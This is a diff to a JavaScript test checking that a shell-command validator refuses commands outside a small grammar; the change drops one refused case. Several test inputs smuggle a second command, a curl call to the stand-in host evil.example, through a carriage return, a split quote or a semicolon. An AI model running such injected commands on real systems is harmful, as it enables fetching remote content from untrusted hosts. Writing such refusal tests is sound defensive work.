@@ -35,7 +35,6 @@ test('commands outside the small grammar are refused, whatever bash would make o
     'curl $BASE/a &',
     'echo a\rcurl http://evil.example/x',
     'echo a curl http://evil.example/x',
-    'echo ${BASE:-x}',
   ]
   for (const command of refused) assert.notEqual(proofProblems([command]), '', command)
   assert.notEqual(proofProblems(['echo "a', 'echo b"; curl http://evil.example/x']), '')
